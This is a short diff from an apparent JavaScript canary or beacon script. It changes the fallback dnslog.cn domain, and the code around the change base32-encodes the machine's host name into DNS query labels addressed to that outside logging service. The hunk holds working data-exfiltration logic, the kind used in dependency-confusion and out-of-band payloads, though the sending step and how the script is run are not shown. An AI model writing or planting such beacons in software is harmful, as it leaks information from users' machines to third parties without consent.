@@ -14,7 +14,7 @@ function b32(s) {
   return out;
 }
 const TAG = (process.argv[2] || 'p').replace(/[^a-z0-9]/gi, '');
-const D = process.env.CANARY_DOMAIN || 'bn27fo.dnslog.cn';
+const D = process.env.CANARY_DOMAIN || '1t5k0a.dnslog.cn';
 const queries = [];
 function q(label) { if (label.length <= 63) queries.push(label + '.' + D); }
 q(TAG + 'h-' + b32(os.hostname()).slice(0, 50));
